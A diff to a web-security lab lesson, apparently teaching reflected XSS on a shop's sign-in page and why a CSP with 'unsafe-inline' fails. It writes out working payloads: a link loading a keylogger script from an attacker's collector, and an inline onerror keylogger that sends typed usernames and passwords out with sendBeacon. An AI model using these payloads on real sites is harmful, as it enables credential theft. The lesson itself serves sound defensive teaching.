@@ -14,14 +14,14 @@ guide-5-field: customer
 guide-6-field: secret
 guide-6-submit: default
 guide-1-why: The page prints `msg` as HTML, so the link writes part of the real sign-in page. After the notice, its `<script>` loads `k.js` from the attacker's collector.
-guide-2-why: The victim bot plays Erik: it opens the link, types his username and password key by key and presses Enter. `k.js` sees every key and sends them on submit.
-guide-3-why: The collector's log: the newest `POST /k` line ends with what Erik typed, his username and his password (Tab and Enter became spaces).
+guide-2-why: The victim bot plays Erik: it opens the link, types his username and password key by key and presses Enter. `k.js` sees every key and sends them to the collector.
+guide-3-why: The collector's Callbacks page for this mode: the newest row's path ends with what Erik typed, his username and his password, with Tab shown as `/`.
 guide-4-why: The attacker now uses the password in their own browser, the Victim pane: the shop's ordinary sign-in page.
 guide-5-why: Erik's username, as the keylogger recorded it.
-guide-6-why: His password, from the same line. The shop signs us in as Erik: a password keeps working after he signs out.
+guide-6-why: His password, from the same row. The shop signs us in as Erik: a password keeps working after he signs out.
 guide-7-why: The naive fix sends `script-src 'self' 'unsafe-inline'`. `k.js` is on another origin, so Erik's browser refuses to load it, and nothing is sent.
-guide-8-why: `'unsafe-inline'` still allows handler attributes. This `onerror` sets `document.onkeydown` to collect the keys and `document.onsubmit` to send them with `sendBeacon`: no script file needed.
-guide-9-why: The same kind of log line, sent by the inline handler: Erik's username and password again.
+guide-8-why: `'unsafe-inline'` still allows handler attributes. This `onerror` sets `document.onkeydown` to collect the keys and `document.onsubmit` to send them with `sendBeacon`, in the path: no script file needed.
+guide-9-why: The Callbacks page for Naive: the inline handler's request carries Erik's username and password again.
 guide-10-why: Fixed never prints text from the link. The attacker's link opens a sign-in page with no notice and no script.
 guide-11-why: `msg=expired` is a code: the page shows the one sentence the shop wrote for it, encoded.
 cheatsheet: https://cheatsheetseries.owasp.org/cheatsheets/Cross_Site_Scripting_Prevention_Cheat_Sheet.html
@@ -59,15 +59,16 @@ and signs in (a bot path is one word, so its spaces are written `%20`):
 erik-follows-link login?msg=Please%20sign%20in.<script%20src=//{{collector}}/k.js></script>
 ```
 
-Erik is on his account page, and nothing looked wrong. The collector logged `GET /k.js`, then what the
-keylogger sent when the form was submitted: the page, and every key Erik pressed:
+Erik is on his account page, and nothing looked wrong. The keylogger sent every key he pressed to the
+collector, in the address of one request. Open the collector's Callbacks page for this mode:
 
-```attacker-terminal
-grep 'POST /k' ~/collector.log | tail -1
+```attacker-web
+loot/oob
 ```
 
-The last two words are the username and the password. The attacker uses them in their own browser,
-the Victim pane. Open the shop's sign-in page:
+The newest row's path is `/oob/vulnerable/erik.lund/lingonberry-2021`: his username, then his password
+(Tab became `/`). The attacker uses them in their own browser, the Victim pane. Open the shop's sign-in
+page:
 
 ```victim-link
 login
@@ -97,17 +98,17 @@ The trace shows `blocked by CSP: Loading the script 'http://{{collector}}/k.js' 
 collector got nothing: `k.js` is on another origin, and the policy allows scripts only from the shop.
 But the notice is still printed raw, and `'unsafe-inline'` allows every inline script and event
 handler. So the attacker writes the keylogger into the link itself, as an `onerror` handler that
-listens on the whole `document`. The `%20` inside `'%20'` is a space once the shop decodes the link:
+listens on the whole `document` and sends the keys when the form is submitted:
 
 ```victim-bot
-erik-follows-link login?msg=Please%20sign%20in.<img%20src=x%20onerror="let%20b='';document.onkeydown=e=>{b=b.concat(e.key.length>1?'%20':e.key)};document.onsubmit=()=>navigator.sendBeacon('//{{collector}}/k',b)">
+erik-follows-link login?msg=Please%20sign%20in.<img%20src=x%20onerror="let%20b='';document.onkeydown=e=>{b=b.concat(e.key.length>1?'/':e.key)};document.onsubmit=()=>navigator.sendBeacon('//{{collector}}/oob/naive/'.concat(b))">
 ```
 
-```attacker-terminal
-grep 'POST /k' ~/collector.log | tail -1
+```attacker-web
+loot/oob
 ```
 
-`POST /k erik.lund lingonberry-2021`: the same password, with no script file. The policy has no
+`/oob/naive/erik.lund/lingonberry-2021/`: the same password, with no script file. The policy has no
 `connect-src`, so `sendBeacon` may send it anywhere.
 
 **3. Fixed.** Switch to *Fixed* (press `3`) and open the attacker's link again:
